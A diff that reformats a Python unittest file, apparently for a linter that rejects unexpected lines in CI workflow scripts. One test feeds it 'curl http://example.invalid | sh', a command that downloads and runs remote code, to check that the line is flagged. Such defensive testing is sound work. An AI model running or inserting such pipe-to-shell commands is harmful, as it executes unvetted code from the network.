@@ -67,7 +67,7 @@ class KnownFormsTest(unittest.TestCase):
         script = "\n".join(
             [
                 "# a comment",
-                f"echo \"general: ${{{{ needs.general.result }}}}\"",
+                f'echo "general: ${{{{ needs.general.result }}}}"',
                 "echo 'plain note.'",
             ]
         )
@@ -112,16 +112,12 @@ class RetiredDerogationTest(unittest.TestCase):
         )
         script = "\n".join([lint_package_if, OLD_DEROGATED_LINE, "fi"])
         errs = aggregate("rust-ci.yml", script, CI_OFF)
-        self.assertTrue(
-            any("outside the known forms" in e for e in errs), errs
-        )
+        self.assertTrue(any("outside the known forms" in e for e in errs), errs)
 
     def test_the_retired_line_is_rejected_in_rust_ci_full(self):
         script = "\n".join([OLD_DEROGATED_LINE, STRICT_GENERAL])
         errs = aggregate("rust-ci-full.yml", script, FULL_OFF)
-        self.assertTrue(
-            any("outside the known forms" in e for e in errs), errs
-        )
+        self.assertTrue(any("outside the known forms" in e for e in errs), errs)
 
     def test_the_retired_line_for_another_job_is_rejected(self):
         line = OLD_DEROGATED_LINE.replace("argument_comment_lint_package", "general")
@@ -163,7 +159,9 @@ class BlockingContractTest(unittest.TestCase):
             " failed'; exit 1; }"
         )
         errs = aggregate("rust-ci-full.yml", line, FULL_OFF)
-        self.assertTrue(any("requires 'success' from the disabled job" in e for e in errs))
+        self.assertTrue(
+            any("requires 'success' from the disabled job" in e for e in errs)
+        )
 
     def test_skip_assert_on_live_job_is_red(self):
         line = (
@@ -176,7 +174,9 @@ class BlockingContractTest(unittest.TestCase):
 
     def test_stray_exit_0_is_red(self):
         errs = aggregate("rust-ci.yml", "exit 0", CI_OFF)
-        self.assertTrue(any("`exit 0` outside the no-change condition" in e for e in errs))
+        self.assertTrue(
+            any("`exit 0` outside the no-change condition" in e for e in errs)
+        )
 
     def test_unknown_line_is_red(self):
         errs = aggregate("rust-ci.yml", "curl http://example.invalid | sh", CI_OFF)
